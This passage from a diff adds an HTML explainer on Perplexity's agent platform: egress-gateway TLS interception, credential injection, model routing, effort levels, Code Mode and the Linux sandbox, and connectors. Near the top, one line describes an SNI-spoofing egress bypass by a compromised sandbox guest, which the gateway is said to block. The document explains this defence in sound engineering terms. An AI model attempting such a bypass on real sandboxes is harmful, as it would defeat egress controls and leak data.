+    <text x="16" y="303" fill="#e6eef7" font-size="10.6">A compromised guest cannot open a raw TCP connection to an attacker IP while sending an exempted hostname in TLS SNI.</text>
+    <text x="16" y="320" fill="#e6eef7" font-size="10.6">Without a live observed DNS lookup linking that hostname to that destination IP, Net-gateway enforces normal TLS interception.</text>
+   </g>
+  </svg>
+  <figcaption class="cap">Sources: SPACE Architecture (TLS interception exemptions) <a class="ref" href="#ref-4">[4]</a>, Full network policies through ECW <a class="ref" href="#ref-9">[9]</a>, and Operator egress profiles <a class="ref" href="#ref-10">[10]</a>.</figcaption>
+ </figure>
+
+ <div class="two">
+  <div class="card">
+   <span class="tag">Credential rules</span>
+   <h3>Strict HTTP method scoping</h3>
+   <p>Credential rules in <code>NetworkPolicyV1</code> explicitly list which HTTP methods receive injected headers: <code>GET</code>, <code>POST</code>, and <code>HEAD</code> are supported, and a <code>GET</code> grant does <em>not</em> implicitly allow <code>HEAD</code> <a class="ref" href="#ref-9">[9]</a>. Because credentials are injected at the egress gateway outside the guest VM, even a root process inside the microVM cannot dump the secret or replay it against an unapproved domain <a class="ref" href="#ref-4">[4]</a> <a class="ref" href="#ref-9">[9]</a>.</p>
+  </div>
+  <div class="card">
+   <span class="tag">Policy composition</span>
+   <h3>Operator egress profiles</h3>
+   <p>Operators configure named additive profiles in <code>SPACE_EGRESS_PROFILES</code> using exact domains, IPs, or CIDRs—never wildcard domains <a class="ref" href="#ref-10">[10]</a>. Federated sandbox creates select profiles with <code>X-Space-Egress-Profiles: +sensor -audit</code>; the selection is saved immutably in PostgreSQL's <code>egress_profiles</code> array, while explicit tenant and platform denies always outrank profile allows <a class="ref" href="#ref-10">[10]</a>.</p>
+  </div>
+ </div>
+</div></section>
+
+<section class="band" id="multi-model"><div class="wrap">
+ <h2>Multi-model orchestration: modes, two-level routing, and effort levels</h2>
+ <p>Unlike harnesses tied to one model family, Perplexity's platform treats models as swappable execution engines across Anthropic, OpenAI, Google, xAI, Z.AI, DeepSeek, Moonshot AI, NVIDIA, Amazon, and Perplexity <a class="ref" href="#ref-12">[12]</a> <a class="ref" href="#ref-13">[13]</a>. Depending on which layer you interact with, Perplexity exposes multi-model orchestration in three distinct ways:</p>
+ <ol>
+  <li><b>Perplexity Computer modes &amp; models:</b> Calling <code>models_list</code> on Computer MCP returns the exact <code>modes</code> (<code>light</code>, <code>standard</code>, <code>high</code>, <code>ultra</code>) and individual <code>models</code> (each tagged with a <code>fast</code> boolean and allowed <code>efforts</code> from <code>none</code> to <code>max</code>) permitted by your plan, region, and organization policy <a class="ref" href="#ref-1">[1]</a>. You pass either <code>mode</code> or <code>model</code> (+ optional <code>effort</code>)—never both—and passing a new setting on an existing <code>thread_id</code> switches that thread going forward <a class="ref" href="#ref-1">[1]</a>.</li>
+  <li><b>Orchestrator API two-level routing (<code>perplexity/auto</code>):</b> On <code>api.perplexity.ai/orchestrator/v1</code> (accepting OpenAI Chat Completions, OpenAI Responses, and Anthropic Messages schemas), setting <code>model: "perplexity/auto"</code> activates a fast <b>decision model</b> that routes every request across 1–5 user-defined routes (or the default policy of <code>openai/gpt-6.1-sol</code> plus a <code>simple</code> route to <code>openai/gpt-6-luna</code>) <a class="ref" href="#ref-11">[11]</a>. Below that, automatic <b>provider routing</b> distributes traffic across healthy deployments of the chosen model <a class="ref" href="#ref-11">[11]</a>.</li>
+  <li><b>Agent API effort levels, Profiles, and fallback chains:</b> On <code>POST /v1/agent</code>, callers choose between six Perplexity-tuned <code>effort</code> levels (<code>fast</code> through <code>ultra</code>), reusable organization-owned <code>profiles</code>, or an explicit cross-provider <code>models</code> fallback chain of up to five models tried in order <a class="ref" href="#ref-14">[14]</a> <a class="ref" href="#ref-15">[15]</a> <a class="ref" href="#ref-16">[16]</a>.</li>
+ </ol>
+
+ <figure class="diag">
+  <div class="bar"><b>Two-level routing &amp; automatic deployment failover in the Orchestrator API</b><button class="btn" data-copy="m2">Copy Mermaid</button></div>
+  <div class="mm"><pre class="mermaid" id="m2">flowchart TD
+  Req["Incoming request
+(Chat Completions, Responses, or Messages)
+model: perplexity/auto + 1..5 routes"] --> Gate["Rate limit &amp; balance check
+(rejected before router; 429 unbilled)"]
+  Gate --> Filter["Level 1a: Compatibility filter
+Removes models failing usage tier, ZDR,
+org policy, or request parameters"]
+  Filter -- "0 models left" --> Err400["HTTP 400
+no model in this route is compatible"]
+  Filter -- "1 model left" --> Single["outcome: single_model
+(decision model runs only if reasoning_effort=auto)"]
+  Filter -- "2+ models left" --> Media{"Contains images,
+audio, video, or files?"}
+
+  Media -- "Yes" --> MediaDef["outcome: media_input
+Routes directly to default_model"]
+  Media -- "No" --> Decider["Level 1b: Decision model
+Reads system prompt, first user msg, recent turns,
+tool calls &amp; route descriptions ONLY
+(never sees route names or model IDs)"]
+
+  Decider -- "(1) Matched route" --> Picked["outcome: routed
+Sets x-perplexity-autoroute-route
+&amp; x-perplexity-autoroute-confidence"]
+  Decider -- "(2) none or timeout" --> Fallback["outcome: routed (none) or fallback
+Uses default_model"]
+
+  Picked --> Effort{"reasoning_effort:
+auto?"}
+  Fallback --> Effort
+  Single --> Effort
+  MediaDef --> Prov
+
+  Effort -- "Yes" --> SetEff["Writes low / medium / high
+into format-specific effort field"]
+  Effort -- "No" --> Prov
+  SetEff --> Prov["Level 2: Provider / deployment router
+Scores deployments by error rate, capacity, latency
+Best-effort cache affinity via x-session-id / prompt_cache_key"]
+
+  Prov --> CallDep["Invoke deployment"]
+  CallDep -- "Provider error / 429 / TTFT or duration timeout" --> Retry{"Another healthy
+deployment exists?"}
+  Retry -- "Yes" --> CallDep
+  Retry -- "No" --> Fail429["HTTP 429 + Retry-After
+(unbilled if zero output produced)"]
+  CallDep -- "Invalid request / context overflow" --> Fail400["HTTP 400 (never retried)"]
+  CallDep -- "Success" --> OK["Response + x-perplexity-autoroute-* headers
+Billed at served model's published rate"]</pre></div>
+  <figcaption class="cap">Source: Perplexity Orchestrator API — Routing &amp; Reliability <a class="ref" href="#ref-11">[11]</a>. Three subtle details: the decision model never sees route names or model IDs (only descriptions), media payloads bypass classification straight to <code>default_model</code>, and turns within one conversation can be served by different models—each keeping its own prompt cache.</figcaption>
+ </figure>
+
+ <h3>The six Agent API effort levels: from 1-step lookup to 300-step sandbox</h3>
+ <p>In the Agent API, an <b>effort level</b> is not just a reasoning knob (it is completely separate from <code>reasoning.effort</code>) <a class="ref" href="#ref-14">[14]</a>. Each effort level is a complete, versioned harness preset bundling a model, step budget, reasoning setting, search configuration, prompt-cache key, and tool suite—and Perplexity lets you track it dynamically (<code>effort="high"</code>), pin an exact release (<code>effort="high@2026-12-01.0"</code>), freeze its public fields inline, or save your own versioned <b>Profile</b> <a class="ref" href="#ref-14">[14]</a> <a class="ref" href="#ref-15">[15]</a>.</p>
+
+ <figure class="svgbox">
+  <svg viewBox="0 0 780 370" role="img" aria-label="Six-tier visual ladder of Perplexity Agent API effort levels from lowest to highest. Column 1 fast: openai/gpt-6-luna with gpt-5.6-luna fallback, max_steps 1, reasoning none, priority tier, fast web_search only, parallel tool calls off. Column 2 low: openai/gpt-6-luna, max_steps 5, reasoning minimal, fast web_search plus fetch_url (10k token budget). Column 3 medium: openai/gpt-6-luna, max_steps 15, reasoning medium, fast web_search plus fetch_url. Column 4 high (high@2026-12-01.0): openai/gpt-6.1-terra, max_steps 40, reasoning medium, turns ON Code Mode plus web_search, fetch_url and sandbox. Column 5 xhigh (xhigh@2026-12-01.0): openai/gpt-6.2-sol, max_steps 300, reasoning high, Code Mode plus web_search, finance_search, sandbox, auto built-in skills, and 150,000-token context compaction. Column 6 ultra: anthropic/claude-opus-5-5, no frozen config, Code Mode on, maximum coverage for long background runs. Footer notes dynamic prompt_cache_key reuse and 128,000 per-generation output ceiling.">
+   <g font-family="Inter" font-size="10.5">
+    <text x="0" y="20" fill="currentColor" font-family="Outfit" font-weight="700" font-size="16.5">Agent API effort levels: models, step budgets, and the Code Mode jump</text>
+
+    <!-- 6 columns: width 122, gap 9.6 -> 6*122 + 5*9.6 = 780 -->
+    <!-- Col 1: fast -->
+    <rect x="0" y="38" width="122" height="252" rx="10" fill="#e3f3fc" stroke="#10223a" stroke-width="1.4"/>
+    <rect x="0" y="38" width="122" height="36" rx="10" fill="#10223a"/>
+    <text x="61" y="61" fill="#ffffff" text-anchor="middle" font-family="Outfit" font-weight="700" font-size="13.5">fast</text>
+    <text x="10" y="92" fill="#10223a" font-weight="700" font-size="10.2">Model</text>
+    <text x="10" y="106" fill="#10223a" font-family="JetBrains Mono,monospace" font-size="9.2">gpt-6-luna</text>
+    <text x="10" y="119" fill="#4a5d75" font-size="9">+ gpt-5.6-luna</text>
+    <text x="10" y="139" fill="#10223a" font-weight="700" font-size="10.2">Loop &amp; reasoning</text>
+    <text x="10" y="153" fill="#10223a" font-size="10">1 step · none</text>
+    <text x="10" y="167" fill="#10223a" font-size="9.5">priority tier</text>
+    <text x="10" y="188" fill="#10223a" font-weight="700" font-size="10.2">Tools</text>
+    <text x="10" y="203" fill="#10223a" font-size="9.8">• web_search</text>
+    <text x="18" y="216" fill="#4a5d75" font-size="9.2">(fast, max 10)</text>
+    <text x="10" y="236" fill="#10223a" font-size="9.4">No parallel tools</text>
+    <rect x="10" y="256" width="102" height="24" rx="6" fill="#ffffff"/>
+    <text x="61" y="272" fill="#10223a" text-anchor="middle" font-weight="600" font-size="9.5">Direct tool calls</text>
+
+    <!-- Col 2: low -->
+    <rect x="131" y="38" width="122" height="252" rx="10" fill="#e3f3fc" stroke="#10223a" stroke-width="1.4"/>
+    <rect x="131" y="38" width="122" height="36" rx="10" fill="#10223a"/>
+    <text x="192" y="61" fill="#ffffff" text-anchor="middle" font-family="Outfit" font-weight="700" font-size="13.5">low</text>
+    <text x="141" y="92" fill="#10223a" font-weight="700" font-size="10.2">Model</text>
+    <text x="141" y="106" fill="#10223a" font-family="JetBrains Mono,monospace" font-size="9.2">gpt-6-luna</text>
+    <text x="141" y="139" fill="#10223a" font-weight="700" font-size="10.2">Loop &amp; reasoning</text>
+    <text x="141" y="153" fill="#10223a" font-size="10">5 steps · minimal</text>
+    <text x="141" y="167" fill="#10223a" font-size="9.5">step reminders on</text>
+    <text x="141" y="188" fill="#10223a" font-weight="700" font-size="10.2">Tools</text>
+    <text x="141" y="203" fill="#10223a" font-size="9.8">• web_search (15)</text>
+    <text x="141" y="218" fill="#10223a" font-size="9.8">• fetch_url (10k)</text>
+    <text x="141" y="236" fill="#10223a" font-size="9.4">No parallel tools</text>
+    <rect x="141" y="256" width="102" height="24" rx="6" fill="#ffffff"/>
+    <text x="192" y="272" fill="#10223a" text-anchor="middle" font-weight="600" font-size="9.5">Direct tool calls</text>
+
+    <!-- Col 3: medium -->
+    <rect x="262" y="38" width="122" height="252" rx="10" fill="#e3f3fc" stroke="#10223a" stroke-width="1.4"/>
+    <rect x="262" y="38" width="122" height="36" rx="10" fill="#10223a"/>
+    <text x="323" y="61" fill="#ffffff" text-anchor="middle" font-family="Outfit" font-weight="700" font-size="13.5">medium</text>
+    <text x="272" y="92" fill="#10223a" font-weight="700" font-size="10.2">Model</text>
+    <text x="272" y="106" fill="#10223a" font-family="JetBrains Mono,monospace" font-size="9.2">gpt-6-luna</text>
+    <text x="272" y="139" fill="#10223a" font-weight="700" font-size="10.2">Loop &amp; reasoning</text>
+    <text x="272" y="153" fill="#10223a" font-size="10">15 steps · medium</text>
+    <text x="272" y="167" fill="#10223a" font-size="9.5">parallel tools on</text>
+    <text x="272" y="188" fill="#10223a" font-weight="700" font-size="10.2">Tools</text>
+    <text x="272" y="203" fill="#10223a" font-size="9.8">• web_search (15)</text>
+    <text x="272" y="218" fill="#10223a" font-size="9.8">• fetch_url (10k)</text>
+    <text x="272" y="236" fill="#10223a" font-size="9.4">Multi-hop research</text>
+    <rect x="272" y="256" width="102" height="24" rx="6" fill="#ffffff"/>
+    <text x="323" y="272" fill="#10223a" text-anchor="middle" font-weight="600" font-size="9.5">Direct tool calls</text>
+
+    <!-- Col 4: high -->
+    <rect x="394" y="38" width="122" height="252" rx="10" fill="#10223a"/>
+    <rect x="394" y="38" width="122" height="36" rx="10" fill="#4fb3e8"/>
+    <text x="455" y="61" fill="#10223a" text-anchor="middle" font-family="Outfit" font-weight="700" font-size="13.5">high</text>
+    <text x="404" y="92" fill="#4fb3e8" font-weight="700" font-size="10.2">Model</text>
+    <text x="404" y="106" fill="#ffffff" font-family="JetBrains Mono,monospace" font-size="9.2">gpt-6.1-terra</text>
+    <text x="404" y="119" fill="#9fb3c8" font-size="8.8">2026-12-01.0</text>
+    <text x="404" y="139" fill="#4fb3e8" font-weight="700" font-size="10.2">Loop &amp; reasoning</text>
+    <text x="404" y="153" fill="#e6eef7" font-size="10">40 steps · medium</text>
+    <text x="404" y="188" fill="#4fb3e8" font-weight="700" font-size="10.2">Programmatic tools</text>
+    <text x="404" y="203" fill="#e6eef7" font-size="9.8">• web_search</text>
+    <text x="404" y="217" fill="#e6eef7" font-size="9.8">• fetch_url</text>
+    <text x="404" y="231" fill="#ff7a1a" font-size="9.8" font-weight="600">• sandbox (Linux)</text>
+    <rect x="404" y="256" width="102" height="24" rx="6" fill="#ff7a1a"/>
+    <text x="455" y="272" fill="#10223a" text-anchor="middle" font-weight="700" font-size="9.5">Code Mode ON</text>
+
+    <!-- Col 5: xhigh -->
+    <rect x="526" y="38" width="122" height="252" rx="10" fill="#10223a"/>
+    <rect x="526" y="38" width="122" height="36" rx="10" fill="#4fb3e8"/>
+    <text x="587" y="61" fill="#10223a" text-anchor="middle" font-family="Outfit" font-weight="700" font-size="13.5">xhigh</text>
+    <text x="536" y="92" fill="#4fb3e8" font-weight="700" font-size="10.2">Model</text>
+    <text x="536" y="106" fill="#ffffff" font-family="JetBrains Mono,monospace" font-size="9.2">gpt-6.2-sol</text>
+    <text x="536" y="119" fill="#9fb3c8" font-size="8.8">2026-12-01.0</text>
+    <text x="536" y="139" fill="#4fb3e8" font-weight="700" font-size="10.2">Loop &amp; compaction</text>
+    <text x="536" y="153" fill="#e6eef7" font-size="10">300 steps · high</text>
+    <text x="536" y="167" fill="#ff7a1a" font-size="9.4" font-weight="600">Compacts at 150k</text>
+    <text x="536" y="188" fill="#4fb3e8" font-weight="700" font-size="10.2">Programmatic tools</text>
+    <text x="536" y="203" fill="#e6eef7" font-size="9.8">• web + finance</text>
+    <text x="536" y="217" fill="#ff7a1a" font-size="9.8" font-weight="600">• sandbox (Linux)</text>
+    <text x="536" y="231" fill="#e6eef7" font-size="9.6">• auto built-in skills</text>
+    <rect x="536" y="256" width="102" height="24" rx="6" fill="#ff7a1a"/>
+    <text x="587" y="272" fill="#10223a" text-anchor="middle" font-weight="700" font-size="9.5">Code Mode ON</text>
+
+    <!-- Col 6: ultra -->
+    <rect x="658" y="38" width="122" height="252" rx="10" fill="#10223a"/>
+    <rect x="658" y="38" width="122" height="36" rx="10" fill="#ff7a1a"/>
+    <text x="719" y="61" fill="#10223a" text-anchor="middle" font-family="Outfit" font-weight="700" font-size="13.5">ultra</text>
+    <text x="668" y="92" fill="#4fb3e8" font-weight="700" font-size="10.2">Model</text>
+    <text x="668" y="106" fill="#ffffff" font-family="JetBrains Mono,monospace" font-size="9">claude-opus-5-5</text>
+    <text x="668" y="119" fill="#9fb3c8" font-size="8.8">dynamic only</text>
+    <text x="668" y="139" fill="#4fb3e8" font-weight="700" font-size="10.2">Configuration</text>
+    <text x="668" y="153" fill="#e6eef7" font-size="9.8">No frozen config;</text>
+    <text x="668" y="167" fill="#e6eef7" font-size="9.8">internal settings</text>
+    <text x="668" y="188" fill="#4fb3e8" font-weight="700" font-size="10.2">Best for</text>
+    <text x="668" y="203" fill="#e6eef7" font-size="9.8">Broadest coverage,</text>
+    <text x="668" y="217" fill="#e6eef7" font-size="9.8">long background</text>
+    <text x="668" y="231" fill="#e6eef7" font-size="9.8">runs</text>
+    <rect x="668" y="256" width="102" height="24" rx="6" fill="#ff7a1a"/>
+    <text x="719" y="272" fill="#10223a" text-anchor="middle" font-weight="700" font-size="9.5">Code Mode ON</text>
+
+    <!-- Bottom shared strip -->
+    <rect x="0" y="302" width="780" height="58" rx="9" fill="#12304a"/>
+    <text x="16" y="321" fill="#4fb3e8" font-weight="700" font-size="11">Shared defaults across dynamic effort levels (2026-11-11.0+):</text>
+    <text x="16" y="338" fill="#e6eef7" font-size="10.4">Stable per-effort prompt_cache_key improves cross-request prefix cache hits · Up to 128,000 output tokens per generation.</text>
+    <text x="16" y="353" fill="#e6eef7" font-size="10.4">Tools merge per tool on override (passing one tool overrides only that tool's options without clearing other defaults).</text>
+   </g>
+  </svg>
+  <figcaption class="cap">Source: Perplexity Agent API — Effort Levels <a class="ref" href="#ref-14">[14]</a>. Notice the sharp architectural divide at <code>high</code>, <code>xhigh</code>, and <code>ultra</code>: Perplexity switches from direct tool calling to Code Mode plus a Linux sandbox, and on <code>xhigh</code> enables automatic context compaction at 150,000 tokens.</figcaption>
+ </figure>
+
+ <div class="callout"><b>Two practical gotchas when mixing models and tiers:</b> (1) Orchestrator model access is gated by cumulative spend tiers—xAI, Gemini Flash, Amazon, and open-weight models work at Tier 0, OpenAI and most Anthropic/Gemini 4 models require Tier 1 ($50 cumulative purchases), and Claude Opus 5/5.5 and Claude Fable require Tier 2 ($250), returning HTTP <code>402</code> otherwise <a class="ref" href="#ref-12">[12]</a>. (2) If you list a tool alongside <code>high</code>, <code>xhigh</code>, or <code>ultra</code> <em>without</em> setting <code>allowed_callers</code>, the model calls it directly and Code Mode programs cannot invoke it <a class="ref" href="#ref-14">[14]</a> <a class="ref" href="#ref-17">[17]</a>.</div>
+</div></section>
+
+<section class="band alt" id="code-mode-and-sandbox-api"><div class="wrap">
+ <h2>Code Mode &amp; the Agent API Sandbox: collapsing the tool-call loop</h2>
+ <p>In a standard agent loop, researching four technologies or checking fifty filings forces the LLM to serialize tool calls across turn after turn—streaming megabytes of raw search snippets back through the model's context window on every step. Perplexity's <b>Code Mode</b> (enabled via <code>{"type": "programmatic_tool_calling"}</code> plus <code>allowed_callers: ["programmatic"]</code> on individual tools) flips that pattern: the model writes a short <b>JavaScript program</b> that calls Perplexity tools in parallel, filters and joins the data in memory, and sends only compact values back to the LLM via <code>text(value)</code> <a class="ref" href="#ref-17">[17]</a>.</p>
+
+ <figure class="svgbox">
+  <svg viewBox="0 0 780 346" role="img" aria-label="Side-by-side comparison of Direct Tool Calling versus Code Mode (programmatic_tool_calling). Left side: Direct tool calling shows the model issuing tool calls turn by turn, paying full LLM input tokens to re-read raw search snippets and page extracts across many steps. Right side: Code Mode shows the model emitting a single program item containing JavaScript (using await Promise.all and tools.search_web, tools.bash, tools.share_file, or tools.<server>__<tool>), running inside an isolated JS runtime with no fetch, process, or module imports. The program fans out parallel calls to Web Search, MCP servers, and the Linux Sandbox container, filters results, and calls text() to return only condensed rows inside a program_output item. Bottom strip notes the 10-second cell_id running handoff, opaque fingerprint integrity check on conversation replay, and the Agent API Sandbox's 3-axis billing ($0.03 per started 20-minute block plus model tokens and preinstalled SDK tool calls).">
+   <defs>
+    <marker id="ah-cm" viewBox="0 0 8 8" refX="7" refY="4" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0 0 L8 4 L0 8 z" fill="currentColor"/></marker>
+    <marker id="ah-cm-lt" viewBox="0 0 8 8" refX="7" refY="4" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0 0 L8 4 L0 8 z" fill="#4fb3e8"/></marker>
+   </defs>
+   <g font-family="Inter" font-size="11">
+    <text x="0" y="20" fill="currentColor" font-family="Outfit" font-weight="700" font-size="16.5">Direct tool loop vs. Code Mode (programmatic tool calling) + Linux Sandbox</text>
+
+    <!-- Left panel: Direct tool calling -->
+    <rect x="0" y="36" width="296" height="218" rx="12" fill="#ffffff" stroke="#10223a" stroke-width="1.5"/>
+    <text x="16" y="59" fill="#10223a" font-family="Outfit" font-weight="700" font-size="13.5">Direct tool calling</text>
+    <text x="16" y="75" fill="#4a5d75" font-size="10.2">allowed_callers: ["direct"] (default)</text>
+
+    <rect x="16" y="88" width="264" height="32" rx="7" fill="#e3f3fc"/>
+    <text x="148" y="108" fill="#10223a" text-anchor="middle" font-weight="600" font-size="10.6">Turn 1: LLM calls search_web(q1) → full raw JSON</text>
+
+    <rect x="16" y="128" width="264" height="32" rx="7" fill="#e3f3fc"/>
+    <text x="148" y="148" fill="#10223a" text-anchor="middle" font-weight="600" font-size="10.6">Turn 2: LLM reads raw JSON, calls search_web(q2)</text>
+
+    <rect x="16" y="168" width="264" height="32" rx="7" fill="#e3f3fc"/>
+    <text x="148" y="188" fill="#10223a" text-anchor="middle" font-weight="600" font-size="10.6">Turn 3..N: LLM filters &amp; chains inside context</text>
+
+    <rect x="16" y="210" width="264" height="32" rx="7" fill="#ff7a1a"/>
+    <text x="148" y="230" fill="#10223a" text-anchor="middle" font-weight="700" font-size="10.4">High turn count · raw tool payloads fill context</text>
+
+    <!-- Right panel: Code Mode -->
+    <rect x="314" y="36" width="466" height="218" rx="12" fill="#10223a"/>
+    <text x="330" y="59" fill="#ffffff" font-family="Outfit" font-weight="700" font-size="13.5">Code Mode (programmatic_tool_calling)</text>
+    <text x="764" y="59" fill="#4fb3e8" text-anchor="end" font-size="10.2">No imports · no fetch · no process</text>
+
+    <!-- Model writes JS program -->
+    <rect x="330" y="74" width="212" height="106" rx="8" fill="#12304a" stroke="#4fb3e8" stroke-width="1.2"/>
+    <text x="342" y="92" fill="#4fb3e8" font-weight="700" font-size="10.8">1. Model writes JS (program item)</text>
+    <text x="342" y="110" fill="#e6eef7" font-family="JetBrains Mono,monospace" font-size="9.4">const res = await Promise.all(</text>
+    <text x="342" y="124" fill="#e6eef7" font-family="JetBrains Mono,monospace" font-size="9.4">  qs.map(q =&gt; tools.search_web({q}))</text>
+    <text x="342" y="138" fill="#e6eef7" font-family="JetBrains Mono,monospace" font-size="9.4">);</text>
+    <text x="342" y="152" fill="#ff7a1a" font-family="JetBrains Mono,monospace" font-size="9.4">text(filterRelevant(res));</text>
+    <text x="342" y="168" fill="#9fb3c8" font-size="9.2">try/catch catches ToolError</text>
+
+    <!-- Arrow JS -> Tools -->
+    <path d="M542 118 H564" stroke="#4fb3e8" stroke-width="1.8" marker-end="url(#ah-cm-lt)"/>
+
+    <!-- Parallel tools box -->
+    <rect x="568" y="74" width="196" height="106" rx="8" fill="#4fb3e8"/>
+    <text x="580" y="93" fill="#10223a" font-weight="700" font-size="10.8">2. Parallel tool bindings</text>
+    <text x="580" y="110" fill="#10223a" font-size="9.8">• web_search → search_web, llm</text>
+    <text x="580" y="125" fill="#10223a" font-size="9.8">• sandbox → bash, read, write,</text>
+    <text x="588" y="138" fill="#10223a" font-size="9.6">edit, grep, glob, share_file</text>
+    <text x="580" y="153" fill="#10223a" font-size="9.8">• mcp → &lt;label&gt;__&lt;tool&gt;</text>
+    <text x="580" y="168" fill="#10223a" font-size="9.8">• custom fn → pauses w/ caller_id</text>
+
+    <!-- Return bar -->
+    <rect x="330" y="192" width="434" height="48" rx="8" fill="#e3f3fc"/>
+    <text x="342" y="211" fill="#10223a" font-weight="700" font-size="10.6">3. program_output (code_mode/v1) returns ONLY text() output</text>
+    <text x="342" y="229" fill="#10223a" font-size="10">10s cutoff emits cell_id + "running" · Replay checks fingerprint</text>
+
+    <!-- Bottom Sandbox API note -->
+    <rect x="0" y="268" width="780" height="70" rx="10" fill="#e3f3fc" stroke="#10223a" stroke-width="1.5"/>
+    <text x="16" y="288" fill="#10223a" font-weight="700" font-size="11.2">Agent API Sandbox container (tools: [{"type":"sandbox"}]) — persistent across calls in one response:</text>
+    <text x="16" y="307" fill="#10223a" font-size="10.4">Runs Python &amp; bash with internet + preinstalled Perplexity SDK · stdout/stderr truncates ~1 MiB (use share_file).</text>
+    <text x="16" y="324" fill="#10223a" font-size="10.4">Billed on three axes: $0.03 per started 20-minute container block + model tokens + SDK tool invocations.</text>
+   </g>
+  </svg>
+  <figcaption class="cap">Sources: Perplexity Agent API — Code Mode <a class="ref" href="#ref-17">[17]</a>, Sandbox <a class="ref" href="#ref-18">[18]</a>, and Pricing <a class="ref" href="#ref-22">[22]</a>. Code Mode's JavaScript runtime is distinct from the Linux <code>sandbox</code> container: JS programs orchestrate tools without network or module access, while <code>sandbox</code> runs Python and bash with packages and files.</figcaption>
+ </figure>
+
+ <h3>How the two execution layers complement each other</h3>
+ <p>It is easy to confuse Code Mode with the Agent API <code>sandbox</code> tool—they solve different problems and work best together (as in the <code>high</code> and <code>xhigh</code> effort levels) <a class="ref" href="#ref-14">[14]</a> <a class="ref" href="#ref-17">[17]</a> <a class="ref" href="#ref-18">[18]</a>:</p>
+ <ul>
+  <li><b>Code Mode (<code>programmatic_tool_calling</code>)</b> runs a lightweight, stateless JavaScript coordinator (variables do not persist to the next program, and <code>fetch</code>, <code>process</code>, and module imports are blocked) <a class="ref" href="#ref-17">[17]</a>. Its job is fanning out parallel tool calls (<code>Promise.all</code>), chaining one tool's output into another, invoking a built-in <code>llm</code> extractor inside the script, and pruning noise before anything hits the main model's context <a class="ref" href="#ref-17">[17]</a>. If a program runs longer than 10 seconds, Perplexity emits a <code>program_output</code> containing <code>cell_id</code> and <code>status: "running"</code> while execution continues; when replaying turns manually in <code>input</code>, the client must return the exact opaque <code>fingerprint</code> or the API rejects it with HTTP <code>400</code> <a class="ref" href="#ref-17">[17]</a>.</li>
+  <li><b>The Linux Sandbox (<code>type: "sandbox"</code>)</b> is a persistent container shared across every execution inside a single Agent API response <a class="ref" href="#ref-18">[18]</a>. It runs Python and bash, installs packages over the internet, ships with a preinstalled Perplexity SDK (so Python scripts can call <code>web_search</code> at $0.001/call, <code>fetch_url</code>, and <code>people_search</code> directly without adding those tools to the request), and writes binary or large outputs via <code>share_file</code> (downloaded from <code>GET /v1/agent/{id}/files/{file_id}/content</code>) instead of overflowing the ~1 MiB stdout/stderr cap <a class="ref" href="#ref-18">[18]</a> <a class="ref" href="#ref-22">[22]</a>.</li>
+  <li><b>Long runs without dropped sockets:</b> Both Code Mode and Sandbox pair with <b>Background Mode</b> (<code>background: true</code>). You can submit and poll <code>GET /v1/agent/{id}</code>, or combine <code>background: true</code> with <code>stream: true</code> and reconnect after a drop using <code>starting_after=N</code> from the last <code>sequence_number</code> <a class="ref" href="#ref-18">[18]</a>.</li>
+ </ul>
+</div></section>
+
+<section class="band" id="connectors-mcp-skills"><div class="wrap">
+ <h2>Connectors, remote MCP, and progressive-disclosure Skills</h2>
+ <p>Cloud sandboxes are only half the story: to act as a real digital worker, Perplexity has to read and write across SaaS systems (Slack, GitHub, Notion, Gmail, Snowflake, Linear, Datadog) without forcing developers to paste raw OAuth tokens into prompts or waste tens of thousands of tokens loading unused tool schemas <a class="ref" href="#ref-1">[1]</a> <a class="ref" href="#ref-19">[19]</a> <a class="ref" href="#ref-20">[20]</a> <a class="ref" href="#ref-21">[21]</a>.</p>
+
+ <figure class="svgbox">
+  <svg viewBox="0 0 780 374" role="img" aria-label="Architecture diagram comparing Perplexity's three connector and MCP integration paths at the top, and diagramming the GitHub Sandbox-Credential Bridge switch at the bottom. Top row shows three columns: 1. Perplexity Computer OAuth Connectors (400+ SaaS integrations via one-click browser OAuth, mid-task auth_required and notify_connected handoff, optional_auth_requests for non-blocking reconnects); 2. Agent API Project Connectors (managed catalog such as connector_github, connector_slack, connector_googledrive, connector_datadog, connector_linear, connector_notion plus custom remote MCP via Streamable HTTP or SSE; credentials stored once in Project vault; deferred tool discovery ON by default via tool_search_output); 3. Agent API Per-Request MCP (type: mcp, caller supplies server_url and authorization each call, Streamable HTTP only, eager schema loading by default unless defer_loading: true, no Sandbox credential bridge). Bottom callout box shows the GitHub connector + Sandbox fork: when allowed_tools is omitted and require_approval is omitted, null, or never, GitHub credentials bridge into the Sandbox so git and gh CLIs run directly and emit sandbox_results; setting allowed_tools OR any other require_approval policy disables the Sandbox credential bridge and routes GitHub through mcp_call items so per-call mcp_approval_request pauses work.">
+   <g font-family="Inter" font-size="10.8">
+    <text x="0" y="20" fill="currentColor" font-family="Outfit" font-weight="700" font-size="16.5">Three ways Perplexity connects external tools—and the GitHub Sandbox switch</text>
+
+    <!-- Col 1: Computer OAuth -->
+    <rect x="0" y="36" width="248" height="174" rx="11" fill="#4fb3e8"/>
+    <text x="14" y="58" fill="#10223a" font-family="Outfit" font-weight="700" font-size="13">1. Computer OAuth Connectors</text>
+    <text x="14" y="76" fill="#10223a" font-size="10.5" font-weight="600">Perplexity Computer (400+ services)</text>
+    <text x="14" y="96" fill="#10223a" font-size="10.4">• One-click user OAuth in browser</text>
+    <text x="14" y="113" fill="#10223a" font-size="10.4">• Gmail, Outlook, Slack, GitHub, Jira,</text>
+    <text x="22" y="127" fill="#10223a" font-size="10.4">Snowflake, Salesforce, Stripe, etc.</text>
+    <text x="14" y="145" fill="#10223a" font-size="10.4">• Missing auth pauses with auth_required</text>
+    <text x="14" y="162" fill="#10223a" font-size="10.4">• Resumes via notify_connected</text>
+    <text x="14" y="180" fill="#10223a" font-size="10.2" font-weight="600">• Non-blocking hints: optional_auth_requests</text>
+
+    <!-- Col 2: Agent API Project Connectors -->
+    <rect x="266" y="36" width="248" height="174" rx="11" fill="#10223a"/>
+    <text x="280" y="58" fill="#ffffff" font-family="Outfit" font-weight="700" font-size="13">2. Agent API Connectors</text>
+    <text x="280" y="76" fill="#4fb3e8" font-size="10.5" font-weight="600">type: "connector" (Project-scoped)</text>
+    <text x="280" y="96" fill="#e6eef7" font-size="10.4">• Managed: github, slack, googledrive,</text>
+    <text x="288" y="110" fill="#e6eef7" font-size="10.4">datadog, linear, notion</text>
